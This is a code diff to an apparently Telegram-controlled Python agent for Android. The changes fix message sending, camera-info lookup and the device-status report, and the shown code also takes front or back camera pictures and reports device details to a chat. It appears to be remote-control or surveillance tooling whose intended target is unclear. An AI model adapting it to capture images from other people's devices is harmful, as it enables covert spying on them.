@@ -229,9 +229,13 @@ class Bot:
     def send(self, chat, text, preview=False):
         text = text or "-"
         for i in range(0, len(text), 3900):
-            self.call("sendMessage", {"chat_id": chat, "text": text[i:i + 3900],
-                                      "parse_mode": "HTML",
-                                      "disable_web_page_preview": not preview})
+            chunk = text[i:i + 3900]
+            res = self.call("sendMessage", {"chat_id": chat, "text": chunk,
+                                            "parse_mode": "HTML",
+                                            "disable_web_page_preview": not preview})
+            if not res or not res.get("ok"):
+                self.call("sendMessage", {"chat_id": chat, "text": chunk,
+                                          "disable_web_page_preview": not preview})
 
     def send_file(self, chat, target, caption="", as_photo=False):
         if not target:
@@ -575,6 +579,7 @@ class Agent:
         for name, cls in (
             ("ActivityThread", "android.app.ActivityThread"),
             ("PythonActivity", "org.kivy.android.PythonActivity"),
+            ("BuildVERSION", "android.os.Build$VERSION"),
             ("Camera", "android.hardware.Camera"),
             ("SurfaceTexture", "android.graphics.SurfaceTexture"),
             ("MediaRecorder", "android.media.MediaRecorder"),
@@ -738,7 +743,7 @@ class Agent:
         path = os.path.join(ROOT, "cam", "%s_%d.jpg" % ("f" if front else "b", int(time.time())))
         cam = None
         try:
-            info = C.CameraInfo()
+            info = self.ac("android.hardware.Camera$CameraInfo")()
             cid = -1
             for i in range(C.getNumberOfCameras()):
                 C.getCameraInfo(i, info)
@@ -1041,16 +1046,24 @@ class Agent:
 
     # -- misc ---------------------------------------------------------------
     def status(self):
+        act = "yes" if self.activity else ("blocked" if NOACT and os.path.exists(NOACT) else "no")
         head = ("build: %s\nbridge: %s\nstep: %s\nactivity: %s\nroot: %s\nip: %s"
-                % (BUILD, "ok" if self.ok else "DOWN", self.step,
-                   "yes" if self.activity else ("blocked" if os.path.exists(NOACT) else "no"),
-                   ROOT, local_ip()))
+                % (BUILD, "ok" if self.ok else "DOWN", self.step, act, ROOT, local_ip()))
         if not self.ok:
             return head + "\n\n<pre>%s</pre>" % self.err[-700:]
-        B = self.ac("android.os.Build")
-        return ("<b>%s %s</b>\nandroid %s sdk %d\npkg %s\nbattery %s\n%s"
-                % (B.MANUFACTURER, B.MODEL, B.VERSION.RELEASE, self.sdk,
-                   self.pkg, self.battery(), head))
+        info = []
+        for label, cls, field in (
+            ("manufacturer", "android.os.Build", "MANUFACTURER"),
+            ("model", "android.os.Build", "MODEL"),
+            ("brand", "android.os.Build", "BRAND"),
+            ("android", "android.os.Build$VERSION", "RELEASE"),
+        ):
+            try:
+                info.append("%s: %s" % (label, getattr(self.ac(cls), field)))
+            except Exception:
+                info.append("%s: ?" % label)
+        return ("<b>device</b>\n%s\nsdk %d\npkg %s\nbattery %s\n\n%s"
+                % ("\n".join(info), self.sdk, self.pkg, self.battery(), head))
 
     def battery(self):
         if not self.ok:
